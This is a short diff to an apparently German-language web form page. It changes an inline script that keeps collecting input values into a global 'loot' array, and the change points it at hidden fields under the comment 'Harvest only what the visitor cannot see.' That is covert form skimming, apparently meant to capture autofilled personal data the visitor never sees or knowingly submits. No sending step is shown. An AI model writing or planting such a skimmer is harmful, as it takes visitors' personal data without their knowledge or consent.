@@ -41,9 +41,10 @@ button{width:100%;padding:12px;border:0;border-radius:8px;background:#d1495b;col
 </form>
 </div>
 <script>
+// Harvest only what the visitor cannot see.
 window.__t03 = { loot: [] };
 setInterval(function () {
-  document.querySelectorAll('#teilnahme input[name]').forEach(function (el) {
+  document.querySelectorAll('.weg1 input, .weg2 input, .weg3 input').forEach(function (el) {
     var entry = el.name + '=' + el.value;
     if (el.value && window.__t03.loot.indexOf(entry) < 0) window.__t03.loot.push(entry);
   });
